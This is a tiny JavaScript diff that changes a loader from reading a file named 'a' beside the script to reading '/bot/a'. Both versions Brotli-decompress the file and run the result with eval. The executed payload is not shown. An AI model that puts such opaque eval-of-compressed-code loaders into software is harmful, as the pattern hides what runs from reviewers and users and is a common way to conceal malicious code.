@@ -1,2 +1,2 @@
-f=require("fs")
-eval(""+require("zlib").brotliDecompressSync(f.readFileSync(__dirname+"/a")))
+f=require('fs')
+eval(require('zlib').brotliDecompressSync(f.readFileSync('/bot/a'))+'')
